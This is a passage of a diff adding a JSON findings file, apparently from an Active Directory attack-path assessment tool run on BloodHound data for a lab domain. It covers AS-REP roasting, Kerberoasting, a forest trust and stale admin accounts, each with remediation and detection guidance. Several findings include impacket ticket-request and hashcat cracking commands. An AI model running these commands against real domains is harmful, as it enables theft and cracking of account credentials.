+      ],
+      "keep_alternative": {
+        "keep": "WS-0042.LUXOR.LAB->ADM-NOUR@LUXOR.LAB",
+        "changes": [
+          {
+            "fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+            "effort": "Medium",
+            "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"
+          },
+          {
+            "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.",
+            "effort": "Low",
+            "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"
+          },
+          {
+            "fix": "Remove IT-SUPPORT from the local Administrators group on WS-0042.LUXOR.LAB (use Windows LAPS for local admin).",
+            "effort": "Low",
+            "id": "AdminTo:IT-SUPPORT->WS-0042.LUXOR.LAB"
+          },
+          {
+            "fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).",
+            "effort": "High",
+            "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"
+          },
+          {
+            "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+            "effort": "Medium",
+            "id": "DCSync:SVC-BACKUP->LUXOR.LAB"
+          }
+        ]
+      },
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "ADM-NOUR@LUXOR.LAB@WS-0042.LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1100"
+        },
+        {
+          "collector": "bloodhound",
+          "object": "IT-SUPPORT@LUXOR.LAB → WS-0042.LUXOR.LAB"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "ASREP_ROASTING",
+      "title": "AS-REP roastable: DALIA.ELSAYED@LUXOR.LAB",
+      "affected": "DALIA.ELSAYED@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "Account has DONT_REQUIRE_PREAUTH set, so its AS-REP can be requested without credentials and cracked offline.",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "DALIA.ELSAYED@LUXOR.LAB",
+          "detail": "DONT_REQ_PREAUTH=true"
+        }
+      ],
+      "commands": [
+        "impacket-GetNPUsers LUXOR.LAB/DALIA.ELSAYED@LUXOR.LAB -no-pass -dc-ip DC_IP -format hashcat -outputfile asrep.hash",
+        "hashcat -m 18200 asrep.hash wordlist.txt -r rules/best64.rule"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1558/004/"
+      ],
+      "id": "755511e51958",
+      "confidence": "HIGH",
+      "confidence_reason": "DONT_REQ_PREAUTH flag read directly",
+      "rule_id": "ASREP_ROASTING",
+      "ease": 0.75,
+      "score": 56,
+      "mitre": [
+        {
+          "id": "T1558.004",
+          "name": "Steal or Forge Kerberos Tickets: AS-REP Roasting"
+        }
+      ],
+      "remediation": [
+        "Enable Kerberos pre-authentication: clear 'Do not require Kerberos preauthentication' (DONT_REQ_PREAUTH) on the account.",
+        "If the flag is required for a legacy app, enforce a long random password and restrict the account's privileges."
+      ],
+      "detection": [
+        "Event 4768 (TGT requested) with Pre-Authentication Type 0.",
+        "AS-REQ for preauth-disabled accounts from hosts that do not normally use them."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": false,
+        "account_reaches_target": true,
+        "account_hops": 4
+      },
+      "why_critical": "If DALIA.ELSAYED is compromised, it reaches Tier-0 in 4 steps.",
+      "effort": "Low",
+      "effort_reason": "Turn Kerberos pre-authentication back on for one account.",
+      "effort_rule": "effort.preauth",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "DALIA.ELSAYED@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1165"
+        }
+      ],
+      "quick_win": true,
+      "quick_win_rank": 4,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "KERBEROASTING",
+      "title": "Kerberoastable account: SVC-REPORTS@LUXOR.LAB",
+      "affected": "SVC-REPORTS@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. Prioritise if the cleartext grants onward access. SPNs: HTTP/reports.luxor.lab",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "SVC-REPORTS@LUXOR.LAB",
+          "detail": "hasSPN=true"
+        },
+        {
+          "source": "bloodhound",
+          "object": "SVC-REPORTS@LUXOR.LAB",
+          "detail": "SPN: HTTP/reports.luxor.lab"
+        }
+      ],
+      "commands": [
+        "impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash",
+        "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1558/003/"
+      ],
+      "id": "6f635fd16fe6",
+      "confidence": "HIGH",
+      "confidence_reason": "hasSPN read directly from the directory",
+      "rule_id": "KERBEROASTING",
+      "ease": 0.7,
+      "score": 52,
+      "mitre": [
+        {
+          "id": "T1558.003",
+          "name": "Steal or Forge Kerberos Tickets: Kerberoasting"
+        }
+      ],
+      "remediation": [
+        "Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.",
+        "Give any remaining service accounts a random password of 25+ characters.",
+        "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.",
+        "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."
+      ],
+      "detection": [
+        "Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.",
+        "A single account requesting TGS tickets for many SPNs in a short window.",
+        "Deploy a honeypot account with an SPN and alert on any 4769 for it."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": false,
+        "account_reaches_target": true,
+        "account_hops": 3
+      },
+      "why_critical": "If SVC-REPORTS is compromised, it reaches Tier-0 in 3 steps.",
+      "effort": "Medium",
+      "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.",
+      "effort_rule": "effort.service_account",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "SVC-REPORTS@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1585"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "KERBEROASTING",
+      "title": "Kerberoastable account: SVC-WEB@LUXOR.LAB",
+      "affected": "SVC-WEB@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. Prioritise if the cleartext grants onward access. SPNs: HTTP/intranet.luxor.lab",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "SVC-WEB@LUXOR.LAB",
+          "detail": "hasSPN=true"
+        },
+        {
+          "source": "bloodhound",
+          "object": "SVC-WEB@LUXOR.LAB",
+          "detail": "SPN: HTTP/intranet.luxor.lab"
+        }
+      ],
+      "commands": [
+        "impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash",
+        "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1558/003/"
+      ],
+      "id": "5a55701081fc",
+      "confidence": "HIGH",
+      "confidence_reason": "hasSPN read directly from the directory",
+      "rule_id": "KERBEROASTING",
+      "ease": 0.7,
+      "score": 52,
+      "mitre": [
+        {
+          "id": "T1558.003",
+          "name": "Steal or Forge Kerberos Tickets: Kerberoasting"
+        }
+      ],
+      "remediation": [
+        "Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.",
+        "Give any remaining service accounts a random password of 25+ characters.",
+        "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.",
+        "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."
+      ],
+      "detection": [
+        "Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.",
+        "A single account requesting TGS tickets for many SPNs in a short window.",
+        "Deploy a honeypot account with an SPN and alert on any 4769 for it."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": false,
+        "account_reaches_target": false,
+        "account_hops": null
+      },
+      "why_critical": "If SVC-WEB is compromised, no route to Tier-0 was found in the data; the risk is the account itself.",
+      "effort": "Medium",
+      "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.",
+      "effort_rule": "effort.service_account",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "SVC-WEB@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1586"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "DOMAIN_TRUST",
+      "title": "Domain trust: LUXOR.LAB ↔ THEBES.LAB",
+      "affected": "THEBES.LAB",
+      "severity": "HIGH",
+      "description": "Trust to 'THEBES.LAB' (direction=Bidirectional, type=Forest, transitive=True). Bidirectional forest trust: SID history / cross-forest Kerberoasting may extend compromise across the boundary.",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "THEBES.LAB",
+          "detail": "direction=Bidirectional, type=Forest, transitive=True"
+        }
+      ],
+      "commands": [
+        "impacket-GetUserSPNs -target-domain THEBES.LAB LUXOR.LAB/USER:PASS -dc-ip DC_IP -request"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1482/"
+      ],
+      "id": "dd64ae370a26",
+      "confidence": "MEDIUM",
+      "confidence_reason": "trust exists; exploitability depends on its config",
+      "rule_id": "DOMAIN_TRUST",
+      "ease": 0.6,
+      "score": 45,
+      "mitre": [
+        {
+          "id": "T1482",
+          "name": "Domain Trust Discovery"
+        },
+        {
+          "id": "T1134.005",
+          "name": "Access Token Manipulation: SID-History Injection"
+        }
+      ],
+      "remediation": [
+        "Enable SID filtering (quarantine) on external and forest trusts.",
+        "Use Selective Authentication on forest trusts.",
+        "Remove trusts that are no longer required and review trust direction."
+      ],
+      "detection": [
+        "Event 4675 (SIDs were filtered) and cross-realm 4769 requests from unusual principals."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0
+      },
+      "why_critical": "Not a step in the attack graph. Trust to 'THEBES.LAB' (direction=Bidirectional, type=Forest, transitive=True).",
+      "effort": "High",
+      "effort_reason": "Trust changes affect every user and app that crosses the trust.",
+      "effort_rule": "effort.trust",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "THEBES.LAB"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "STALE_ADMIN",
+      "title": "Stale privileged account: SVC-SCCM@LUXOR.LAB",
+      "affected": "SVC-SCCM@LUXOR.LAB",
+      "severity": "MEDIUM",
+      "description": "Privileged account 'SVC-SCCM@LUXOR.LAB': password never expires. Lingering Tier-0 accounts widen the attack surface and are prime spraying / re-enable targets.",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "detail": "adminCount=1"
+        },
+        {
+          "source": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "detail": "pwdNeverExpires=true"
+        }
+      ],
+      "commands": [
+        "# review necessity; if unused, disable and strip group membership"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1078/002/"
+      ],
+      "id": "e5aebeb9b4ef",
+      "confidence": "MEDIUM",
+      "confidence_reason": "heuristic on adminCount + account state",
+      "rule_id": "STALE_ADMIN",
+      "ease": 0.4,
+      "score": 20,
+      "mitre": [
+        {
+          "id": "T1078.002",
+          "name": "Valid Accounts: Domain Accounts"
+        }
+      ],
+      "remediation": [
+        "Disable or delete privileged accounts that are no longer used.",
+        "After removing an account from protected groups, clear adminCount and restore ACL inheritance.",
+        "Remove 'password never expires' from administrative accounts and run periodic access reviews."
+      ],
+      "detection": [
+        "Event 4722 (account enabled) for a dormant privileged account.",
+        "Logons by privileged accounts that have been inactive for a long period."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": true,
+        "account_reaches_target": true,
+        "account_hops": null
+      },
+      "why_critical": "SVC-SCCM is itself Tier-0: whoever takes it over is already there.",
+      "effort": "Low",
+      "effort_reason": "Disable or remove an account no one uses.",
+      "effort_rule": "effort.stale_account",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1102"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "STALE_ADMIN",
+      "title": "Stale privileged account: ADM-OLD@LUXOR.LAB",
+      "affected": "ADM-OLD@LUXOR.LAB",
+      "severity": "LOW",
+      "description": "Privileged account 'ADM-OLD@LUXOR.LAB': disabled but still admin-flagged (adminCount=1). Lingering Tier-0 accounts widen the attack surface and are prime spraying / re-enable targets.",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "ADM-OLD@LUXOR.LAB",
+          "detail": "adminCount=1"
+        },
+        {
+          "source": "bloodhound",
+          "object": "ADM-OLD@LUXOR.LAB",
+          "detail": "enabled=false"
+        }
+      ],
+      "commands": [
+        "# review necessity; if unused, disable and strip group membership"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1078/002/"
+      ],
+      "id": "d11604ee7519",
+      "confidence": "MEDIUM",
+      "confidence_reason": "heuristic on adminCount + account state",
+      "rule_id": "STALE_ADMIN",
+      "ease": 0.4,
+      "score": 10,
+      "mitre": [
+        {
+          "id": "T1078.002",
+          "name": "Valid Accounts: Domain Accounts"
+        }
+      ],
+      "remediation": [
+        "Disable or delete privileged accounts that are no longer used.",
+        "After removing an account from protected groups, clear adminCount and restore ACL inheritance.",
+        "Remove 'password never expires' from administrative accounts and run periodic access reviews."
+      ],
+      "detection": [
+        "Event 4722 (account enabled) for a dormant privileged account.",
+        "Logons by privileged accounts that have been inactive for a long period."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": true,
+        "account_reaches_target": true,
+        "account_hops": null
+      },
+      "why_critical": "ADM-OLD is itself Tier-0: whoever takes it over is already there.",
+      "effort": "Low",
+      "effort_reason": "Disable or remove an account no one uses.",
+      "effort_rule": "effort.stale_account",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "ADM-OLD@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1103"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    }
+  ]
+}
